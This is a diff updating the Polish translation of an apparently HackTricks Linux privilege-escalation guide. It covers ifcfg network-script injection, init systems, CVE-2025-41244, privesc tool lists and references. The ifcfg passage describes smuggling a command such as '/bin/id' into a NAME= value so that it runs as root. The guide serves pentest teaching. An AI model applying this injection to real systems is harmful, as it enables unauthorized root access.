+W systemie rzeczywiście korzystającym z uprzywilejowanych starszych skryptów nieujęte w cudzysłowy przypisanie w pliku `ifcfg-*` odczytywanym jako skrypt powłoki, takie jak `NAME=`, może przekroczyć granicę wykonania kodu. Zweryfikuj dokładny parser, wartość i ścieżkę aktywacji; nie zakładaj interpretacji powłoki na podstawie nazwy pliku ani obecności NetworkManagera. Wrapper dopuszczony przez sudo, który zapisuje dane wejściowe użytkownika do pliku `ifcfg-*`, a następnie wywołuje starsze `ifup`, stanowi odrębną drogę do przekroczenia tej granicy, nawet jeśli użytkownik nie może bezpośrednio edytować pliku.
 
 Na przykład: _/etc/sysconfig/network-scripts/ifcfg-1337_
 
@@ -2302,77 +2304,77 @@ DEVICE=eth0
 
 (_Zwróć uwagę na spację między Network a /bin/id_)
 
-### **init, init.d, systemd i rc.d**
+### <span class="translation-source-anchor" id="init-initd-systemd-and-rcd"></span>**init, init.d, systemd i rc.d**
 
-Katalog `/etc/init.d` zawiera **skrypty** dla System V init (SysVinit), **klasycznego systemu zarządzania usługami w Linuksie**. Znajdują się w nim skrypty do `start`, `stop`, `restart`, a czasem także `reload` usług. Można je uruchamiać bezpośrednio lub za pośrednictwem dowiązań symbolicznych znajdujących się w `/etc/rc?.d/`. W systemach Redhat alternatywną ścieżką jest `/etc/rc.d/init.d`.
+Katalog `/etc/init.d` zawiera **skrypty** dla System V init (SysVinit), **klasycznego systemu zarządzania usługami w Linuksie**. Zawiera skrypty do `start`, `stop`, `restart`, a czasem także `reload` usług. Można je wykonywać bezpośrednio lub za pośrednictwem dowiązań symbolicznych znajdujących się w `/etc/rc?.d/`. Alternatywna ścieżka w systemach Red Hat to `/etc/rc.d/init.d`.
 
-Z kolei `/etc/init` jest powiązany z **Upstart**, nowszym **systemem zarządzania usługami** wprowadzonym przez Ubuntu, który wykorzystuje pliki konfiguracyjne do zarządzania usługami. Mimo przejścia na Upstart skrypty SysVinit są nadal używane wraz z konfiguracjami Upstart dzięki warstwie zgodności w Upstart.
+Z kolei `/etc/init` jest związany z **Upstartem**, nowszym **systemem zarządzania usługami** wprowadzonym przez Ubuntu, który wykorzystuje pliki konfiguracyjne do zarządzania usługami. Mimo przejścia na Upstart skrypty SysVinit nadal są używane równolegle z konfiguracjami Upstarta dzięki warstwie zgodności w Upstarcie.
 
-**systemd** to nowoczesny menedżer inicjalizacji i usług, oferujący zaawansowane funkcje, takie jak uruchamianie demonów na żądanie, zarządzanie automatycznym montowaniem oraz migawki stanu systemu. Porządkuje pliki w katalogu `/usr/lib/systemd/` dla pakietów dystrybucji oraz `/etc/systemd/system/` dla zmian wprowadzanych przez administratora, usprawniając administrację systemem.<sup>[[21]](#references)</sup>
+**systemd** to nowoczesny menedżer inicjalizacji i usług, oferujący zaawansowane funkcje, takie jak uruchamianie demonów na żądanie, zarządzanie automatycznym montowaniem oraz migawki stanu systemu. Porządkuje pliki, umieszczając pliki pakietów dystrybucji w `/usr/lib/systemd/`, a modyfikacje administratora w `/etc/systemd/system/`, usprawniając zarządzanie systemem.<sup>[[21]](#references)</sup>
 
-## Inne sztuczki
+## <span class="translation-source-anchor" id="other-tricks"></span>Inne sztuczki
 
-### Eskalacja uprawnień przez NFS
+### <span class="translation-source-anchor" id="nfs-privilege-escalation"></span>Eskalacja uprawnień przez NFS
 
 
 {{#ref}}
 ../../interesting-files-permissions/nfs-no_root_squash-misconfiguration-pe.md
 {{#endref}}
 
-### Ucieczka z ograniczonych powłok
+### <span class="translation-source-anchor" id="escaping-from-restricted-shells"></span>Ucieczka z ograniczonych powłok
 
 
 {{#ref}}
 ../../main-system-information/escaping-from-limited-bash.md
 {{#endref}}
 
-### Cisco - vmanage
+### <span class="translation-source-anchor" id="cisco---vmanage"></span>Cisco – vManage
 
 
 {{#ref}}
 ../../../network-services-pentesting/cisco-sd-wan-manager-local-privilege-escalation.md
 {{#endref}}
 
-## Frameworki rootowania Androida: nadużycie kanału managera
+## <span class="translation-source-anchor" id="android-rooting-frameworks-manager-channel-abuse"></span>Frameworki rootowania Androida: nadużycia kanału menedżera
 
-Frameworki rootowania Androida często przechwytują syscall, aby udostępnić managerowi w przestrzeni użytkownika funkcje uprzywilejowanego jądra. Słabe uwierzytelnianie managera (np. kontrole podpisu oparte na kolejności FD lub słabe schematy haseł) może umożliwić lokalnej aplikacji podszycie się pod managera i uzyskanie uprawnień root na urządzeniach, które mają już root. Więcej informacji i szczegóły exploita znajdziesz tutaj:
+Frameworki rootowania Androida często podpinają się pod wywołanie systemowe, aby udostępnić uprzywilejowane funkcje jądra menedżerowi działającemu w przestrzeni użytkownika. Słabe uwierzytelnianie menedżera (np. sprawdzanie sygnatur na podstawie kolejności FD lub słabe hasła) może umożliwić lokalnej aplikacji podszycie się pod menedżera i uzyskanie uprawnień roota na urządzeniach, które zostały już zrootowane. Więcej informacji i szczegóły wykorzystania luki znajdziesz tutaj:
 
 
 {{#ref}}
 ../../../mobile-pentesting/android-app-pentesting/android-rooting-frameworks-manager-auth-bypass-syscall-hook.md
 {{#endref}}
 
-## Wykrywanie usług VMware Tools i LPE (CWE-426) przez exec oparty na regex (CVE-2025-41244)
+## <span class="translation-source-anchor" id="vmware-tools-service-discovery-lpe-cwe-426-via-regex-based-exec-cve-2025-41244"></span>Wykrywanie usług VMware Tools — LPE (CWE-426) przez uruchamianie poleceń na podstawie wyrażeń regularnych (CVE-2025-41244)
 
-Wykrywanie usług oparte na regex w VMware Tools/Aria Operations może wyodrębnić ścieżkę do pliku binarnego z wierszy poleceń procesów i uruchomić go z argumentem -v w kontekście uprzywilejowanym. Zbyt liberalne wzorce (np. używające \S) mogą dopasować przygotowane przez atakującego procesy nasłuchujące w zapisywalnych lokalizacjach (np. /tmp/httpd), co może prowadzić do wykonania jako root (CWE-426 Untrusted Search Path).<sup>[[27]](#references)</sup>
+Wykrywanie usług oparte na wyrażeniach regularnych w VMware Tools/Aria Operations może wyodrębnić ścieżkę do pliku binarnego z wierszy poleceń procesów i uruchomić go z argumentem -v w uprzywilejowanym kontekście. Zbyt liberalne wzorce (np. używające \S) mogą dopasować nasłuchujące procesy umieszczone przez atakującego w lokalizacjach z prawem zapisu (np. /tmp/httpd), co może doprowadzić do uruchomienia jako root (CWE-426: niezaufana ścieżka wyszukiwania).<sup>[[27]](#references)</sup>
 
-Więcej informacji i uogólniony wzorzec, który można zastosować w innych stosach wykrywania i monitorowania, znajdziesz tutaj:
+Więcej informacji oraz uogólniony wzorzec, który można zastosować do innych stosów wykrywania i monitorowania, znajdziesz tutaj:
 
 {{#ref}}
 ../../main-system-information/kernel-lpe-cves/vmware-tools-service-discovery-untrusted-search-path-cve-2025-41244.md
 {{#endref}}
 
-## Zabezpieczenia jądra
+## <span class="translation-source-anchor" id="kernel-security-protections"></span>Zabezpieczenia jądra
 
 - [https://github.com/a13xp0p0v/kconfig-hardened-check](https://github.com/a13xp0p0v/kconfig-hardened-check)
 - [https://github.com/a13xp0p0v/linux-kernel-defence-map](https://github.com/a13xp0p0v/linux-kernel-defence-map)
 
-## Więcej pomocy
+## <span class="translation-source-anchor" id="more-help"></span>Więcej pomocy
 
-[Statyczne pliki binarne impacket](https://github.com/ropnop/impacket_static_binaries)
+[Statyczne pliki binarne Impacket](https://github.com/ropnop/impacket_static_binaries)
 
-## Narzędzia Linux/Unix Privesc
+## <span class="translation-source-anchor" id="linuxunix-privesc-tools"></span>Narzędzia do eskalacji uprawnień w systemach Linux/Unix
 
-### **Najlepsze narzędzie do wyszukiwania lokalnych wektorów eskalacji uprawnień w Linuksie:** [**LinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/linPEAS)
+### <span class="translation-source-anchor" id="best-tool-to-look-for-linux-local-privilege-escalation-vectors-linpeas"></span>**Najlepsze narzędzie do wyszukiwania lokalnych wektorów eskalacji uprawnień w systemie Linux:** [**LinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/linPEAS)
 
 **LinEnum**: [https://github.com/rebootuser/LinEnum](https://github.com/rebootuser/LinEnum)(opcja -t)\
-**Enumy**: [https://github.com/luke-goddard/enumy](https://github.com/luke-goddard/enumy)\
-**Unix Privesc Check:** [http://pentestmonkey.net/tools/audit/unix-privesc-check](http://pentestmonkey.net/tools/audit/unix-privesc-check)\
-**Linux Priv Checker:** [www.securitysift.com/download/linuxprivchecker.py](http://www.securitysift.com/download/linuxprivchecker.py)\
+**Wyliczenia**: [https://github.com/luke-goddard/enumy](https://github.com/luke-goddard/enumy)\
+**Kontrola eskalacji uprawnień w systemie Unix:** [http://pentestmonkey.net/tools/audit/unix-privesc-check](http://pentestmonkey.net/tools/audit/unix-privesc-check)\
+**Kontroler uprawnień Linuksa:** [www.securitysift.com/download/linuxprivchecker.py](http://www.securitysift.com/download/linuxprivchecker.py)\
 **BeeRoot:** [https://github.com/AlessandroZ/BeRoot/tree/master/Linux](https://github.com/AlessandroZ/BeRoot/tree/master/Linux)\
-**Kernelpop:** Wyszukiwanie podatności jądra w Linuksie i MAC [https://github.com/spencerdodd/kernelpop](https://github.com/spencerdodd/kernelpop)\
-**Mestaploit:** _**multi/recon/local_exploit_suggester**_\
-**Linux Exploit Suggester:** [https://github.com/mzet-/linux-exploit-suggester](https://github.com/mzet-/linux-exploit-suggester)\
+**Kernelpop:** Wyliczanie luk w jądrze systemów Linux i Mac [https://github.com/spencerdodd/kernelpop](https://github.com/spencerdodd/kernelpop)\
+**Metasploit:** _**multi/recon/local_exploit_suggester**_\
+**Wyszukiwarka exploitów dla Linuksa:** [https://github.com/mzet-/linux-exploit-suggester](https://github.com/mzet-/linux-exploit-suggester)\
 **EvilAbigail (dostęp fizyczny):** [https://github.com/GDSSecurity/EvilAbigail](https://github.com/GDSSecurity/EvilAbigail)\
 **Zbiór dodatkowych skryptów**: [https://github.com/1N3/PrivEsc](https://github.com/1N3/PrivEsc)
 
@@ -2380,43 +2382,43 @@ Więcej informacji i uogólniony wzorzec, który można zastosować w innych sto
 
 ## <span class="translation-source-anchor" id="references"></span>Źródła
 
-- [1] [0xdf – HTB Planning (eskalacja uprawnień przez interfejs Crontab, ponowne użycie danych uwierzytelniających zip -P)](https://0xdf.gitlab.io/2025/09/13/htb-planning.html)
-- [2] [0xdf – HTB Era: spreparowany payload .text_sig dla monitor uruchamianego przez cron](https://0xdf.gitlab.io/2025/11/29/htb-era.html)
-- [3] [0xdf – Holiday Hack Challenge 2025: obejście Neighborhood Watch (przejęcie PATH przez sudo env_keep)](https://0xdf.gitlab.io/holidayhack2025/act1/neighborhood-watch)
+- [1] [0xdf – HTB Planning (eskalacja uprawnień przez interfejs Crontab, ponowne użycie danych logowania zip -P)](https://0xdf.gitlab.io/2025/09/13/htb-planning.html)
+- [2] [0xdf – HTB Era: sfałszowany ładunek .text_sig dla monitora uruchamianego przez cron](https://0xdf.gitlab.io/2025/11/29/htb-era.html)
+- [3] [0xdf – Świąteczne wyzwanie hakerskie 2025: obejście Neighborhood Watch (przejęcie PATH przez sudo env_keep)](https://0xdf.gitlab.io/holidayhack2025/act1/neighborhood-watch)
 - [4] [alseambusher/crontab-ui](https://github.com/alseambusher/crontab-ui)
-- [5] [Podstawowa eskalacja uprawnień w Linuksie](https://blog.g0tmi1k.com/2011/08/basic-linux-privilege-escalation/)
-- [6] [Przewodnik po eskalacji uprawnień w Linuksie](https://payatu.com/guide-linux-privilege-escalation/)
-- [7] [Atak i obrona: techniki eskalacji uprawnień w Linuksie z 2016 roku](https://pen-testing.sans.org/resources/papers/gcih/attack-defend-linux-privilege-escalation-techniques-2016-152744)
+- [5] [Podstawy eskalacji uprawnień w systemie Linux](https://blog.g0tmi1k.com/2011/08/basic-linux-privilege-escalation/)
+- [6] [Przewodnik po eskalacji uprawnień w systemie Linux](https://payatu.com/guide-linux-privilege-escalation/)
+- [7] [Atak i obrona: techniki eskalacji uprawnień w systemie Linux z 2016 roku](https://pen-testing.sans.org/resources/papers/gcih/attack-defend-linux-privilege-escalation-techniques-2016-152744)
 - [8] [Nikt nie spodziewa się wykonania polecenia!](http://0x90909090.blogspot.com/2015/07/no-one-expect-command-execution.html)
-- [9] [Sudo (LD_PRELOAD) (eskalacja uprawnień w Linuksie)](https://touhidshaikh.com/blog/?p=827)
+- [9] [Sudo (LD_PRELOAD) (eskalacja uprawnień w systemie Linux)](https://touhidshaikh.com/blog/?p=827)
 - [10] [lpeworkshop – omówienie ćwiczeń laboratoryjnych - Linux.pdf](https://github.com/sagishahar/lpeworkshop/blob/master/Lab%20Exercises%20Walkthrough%20-%20Linux.pdf)
-- [11] [frizb/Linux-Privilege-Escalation: wskazówki i triki dotyczące eskalacji uprawnień w Linuksie](https://github.com/frizb/Linux-Privilege-Escalation)
+- [11] [frizb/Linux-Privilege-Escalation: wskazówki i porady dotyczące eskalacji uprawnień w systemie Linux](https://github.com/frizb/Linux-Privilege-Escalation)
 - [12] [lucyoa/kernel-exploits](https://github.com/lucyoa/kernel-exploits)
-- [13] [rtcrowley/linux-private-i: narzędzie do enumeracji i eskalacji uprawnień w Linuksie](https://github.com/rtcrowley/linux-private-i)
-- [14] [Czym jest Socket?](https://www.linux.com/news/what-socket/)
-- [15] [Omówienie Peppo (Proving Grounds)](https://muzec0318.github.io/posts/PG/peppo.html)
-- [16] [Poznaj D-BUS](https://www.linuxjournal.com/article/7744)
-- [17] [Pliki wykonywalne SUID — eskalacja uprawnień w Linuksie](https://blog.certcube.com/suid-executables-linux-privilege-escalation/)
-- [18] [Sudo część 2 – eskalacja uprawnień w Linuksie](https://juggernaut-sec.com/sudo-part-2-lpe)
-- [19] [Jak zarządzać ACL w Linuksie](https://linuxconfig.org/how-to-manage-acls-on-linux)
-- [20] [Redhat/CentOS: uzyskanie uprawnień root przez network-scripts](https://vulmon.com/exploitdetails?qidtp=maillist_fulldisclosure&qid=e026a0c5f83df4fd532442e1324ffa4f)
+- [13] [rtcrowley/linux-private-i: narzędzie do enumeracji i eskalacji uprawnień w systemie Linux](https://github.com/rtcrowley/linux-private-i)
+- [14] [Czym jest gniazdo?](https://www.linux.com/news/what-socket/)
+- [15] [Opis rozwiązania Peppo (Proving Grounds)](https://muzec0318.github.io/posts/PG/peppo.html)
+- [16] [Dostań się do D-BUS](https://www.linuxjournal.com/article/7744)
+- [17] [Pliki wykonywalne SUID — eskalacja uprawnień w systemie Linux](https://blog.certcube.com/suid-executables-linux-privilege-escalation/)
+- [18] [Sudo, część 2 — eskalacja uprawnień w systemie Linux](https://juggernaut-sec.com/sudo-part-2-lpe)
+- [19] [Jak zarządzać listami ACL w systemie Linux](https://linuxconfig.org/how-to-manage-acls-on-linux)
+- [20] [Uprawnienia roota w Red Hat/CentOS przez network-scripts](https://vulmon.com/exploitdetails?qidtp=maillist_fulldisclosure&qid=e026a0c5f83df4fd532442e1324ffa4f)
 - [21] [Czym jest systemd?](https://www.linode.com/docs/guides/what-is-systemd/)
-- [22] [0xdf – HTB Eureka (iniekcja arytmetyczna Bash przez logi, pełny łańcuch)](https://0xdf.gitlab.io/2025/08/30/htb-eureka.html)
+- [22] [0xdf – HTB Eureka (wstrzyknięcie arytmetyki Bash przez logi, pełny łańcuch)](https://0xdf.gitlab.io/2025/08/30/htb-eureka.html)
 - [23] [Podręcznik GNU Bash – BASH_ENV (plik startowy dla trybu nieinteraktywnego)](https://www.gnu.org/software/bash/manual/bash.html#index-BASH_005fENV)
-- [24] [0xdf – HTB Environment (sudo env_keep BASH_ENV → root)](https://0xdf.gitlab.io/2025/09/06/htb-environment.html)
+- [24] [0xdf – Środowisko HTB (sudo env_keep BASH_ENV → root)](https://0xdf.gitlab.io/2025/09/06/htb-environment.html)
 - [25] [0xdf – HTB Previous (sudo terraform dev_overrides + eskalacja uprawnień przez dowiązanie symboliczne TF_VAR)](https://0xdf.gitlab.io/2026/01/10/htb-previous.html)
-- [26] [0xdf – HTB Slonik (kopiowanie przez cron pg_basebackup → SUID bash)](https://0xdf.gitlab.io/2026/02/12/htb-slonik.html)
-- [27] [NVISO – Nazwij to, a VMware podniesie uprawnienia (CVE-2025-41244)](https://blog.nviso.eu/2025/09/29/you-name-it-vmware-elevates-it-cve-2025-41244/)
-- [28] [Stratascale – CVE-2025-32463: eskalacja uprawnień przez Sudo Chroot](https://www.stratascale.com/resource/cve-2025-32463-sudo-chroot-elevation-of-privilege/)
-- [29] [Rich Mirch – podatności eskalacji uprawnień w Sudo: CVE-2025-32462 i CVE-2025-32463](https://blog.mirch.io/sudo-elevation-of-privilege-vulnerabilities/)
-- [30] [0xdf – HTB: Browsed](https://0xdf.gitlab.io/2026/03/28/htb-browsed.html)
-- [31] [PEP 3147 – katalogi repozytorium PYC](https://peps.python.org/pep-3147/)
+- [26] [0xdf – HTB Slonik (kopiowanie pg_basebackup przez cron → bash z SUID)](https://0xdf.gitlab.io/2026/02/12/htb-slonik.html)
+- [27] [NVISO – Nazwij to, a VMware to podniesie (CVE-2025-41244)](https://blog.nviso.eu/2025/09/29/you-name-it-vmware-elevates-it-cve-2025-41244/)
+- [28] [Stratascale – CVE-2025-32463: eskalacja uprawnień Sudo przez chroot](https://www.stratascale.com/resource/cve-2025-32463-sudo-chroot-elevation-of-privilege/)
+- [29] [Rich Mirch – luki w Sudo umożliwiające eskalację uprawnień: CVE-2025-32462 i CVE-2025-32463](https://blog.mirch.io/sudo-elevation-of-privilege-vulnerabilities/)
+- [30] [0xdf – HTB: Przeglądane](https://0xdf.gitlab.io/2026/03/28/htb-browsed.html)
+- [31] [PEP 3147 – Katalogi repozytorium PYC](https://peps.python.org/pep-3147/)
 - [32] [Dokumentacja Python importlib](https://docs.python.org/3/library/importlib.html)
-- [33] [polkit/polkit — zgłoszenie #74](https://gitlab.freedesktop.org/polkit/polkit/issues/74)
+- [33] [problem #74 w polkit/polkit](https://gitlab.freedesktop.org/polkit/polkit/issues/74)
 - [34] [mirchr/security-research](https://github.com/mirchr/security-research/blob/master/vulnerabilities/CVE-2018-19788.sh)
-- [35] [Wpis na Twitterze użytkownika @paragonsec](https://twitter.com/paragonsec/status/1071152249529884674)
-- [36] [redsiege.com - Rejestrowanie haseł w Linuksie](https://www.redsiege.com/blog/2019/05/logging-passwords-on-linux)
-- [37] [tech.feedyourhead.at - Szczegóły wyścigu warunków w logrotate](https://tech.feedyourhead.at/content/details-of-a-logrotate-race-condition)
+- [35] [Tweet użytkownika @paragonsec](https://twitter.com/paragonsec/status/1071152249529884674)
+- [36] [redsiege.com – Rejestrowanie haseł w systemie Linux](https://www.redsiege.com/blog/2019/05/logging-passwords-on-linux)
+- [37] [tech.feedyourhead.at – Szczegóły wyścigu w logrotate](https://tech.feedyourhead.at/content/details-of-a-logrotate-race-condition)
 - [38] [Dokumentacja Python 3.10 – `site` i pliki konfiguracji ścieżek](https://docs.python.org/3.10/library/site.html)
 - [39] [0xdf – HTB: SmartHire](https://0xdf.gitlab.io/2026/09/26/htb-smarthire.html)
 {{#include ../../../banners/hacktricks-training.md}}
